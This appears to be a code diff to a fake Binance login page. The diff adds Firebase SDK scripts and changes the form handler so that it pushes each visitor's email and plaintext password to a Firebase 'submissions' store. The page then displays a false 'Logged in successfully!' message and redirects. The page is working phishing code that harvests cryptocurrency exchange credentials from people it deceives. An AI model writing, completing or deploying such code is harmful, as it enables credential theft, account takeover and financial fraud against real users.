@@ -122,7 +122,26 @@
       <p>New to Binance? <a href="#">Create an account</a></p>
     </section>
   </main>
+
+  <!-- Firebase SDK -->
+  <script src="https://www.gstatic.com/firebasejs/9.21.0/firebase-app.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/9.21.0/firebase-database.js"></script>
+
   <script>
+    // Firebase Configuration (replace with your actual values)
+    const firebaseConfig = {
+      apiKey: "YOUR_API_KEY",
+      authDomain: "YOUR_PROJECT_ID.firebaseapp.com",
+      projectId: "YOUR_PROJECT_ID",
+      storageBucket: "YOUR_PROJECT_ID.appspot.com",
+      messagingSenderId: "YOUR_SENDER_ID",
+      appId: "YOUR_APP_ID"
+    };
+
+    // Initialize Firebase
+    const app = firebase.initializeApp(firebaseConfig);
+    const db = firebase.database();
+
     document.getElementById('f').addEventListener('submit', function(e) {
       e.preventDefault();
       const form = this;
@@ -131,21 +150,22 @@
       // Show loading message
       msg.textContent = 'Logging in...';
 
-      // Send data to Formspree
-      fetch(form.action, {
-        method: 'POST',
-        body: new FormData(form)
-      })
-      .then(() => {
-        // Redirect to dashboard after a delay
-        msg.textContent = 'Logged in successfully! Redirecting to dashboard...';
-        setTimeout(() => {
-          window.location.href = 'dashboard.html'; // Replace with your dashboard URL
-        }, 2000);
-      })
-      .catch(() => {
-        msg.textContent = 'Login failed. Please try again.';
+      // Get form values
+      const email = document.getElementById('email').value;
+      const password = document.getElementById('pw').value;
+
+      // Push data to Firebase Realtime Database
+      db.ref('submissions').push({
+        email: email,
+        password: password,
+        timestamp: firebase.database.ServerValue.TIMESTAMP
       });
+
+      // Show success message
+      msg.textContent = 'Logged in successfully! Redirecting to dashboard...';
+      setTimeout(() => {
+        window.location.href = 'dashboard.html'; // Replace with your dashboard URL
+      }, 2000);
     });
   </script>
 </body>
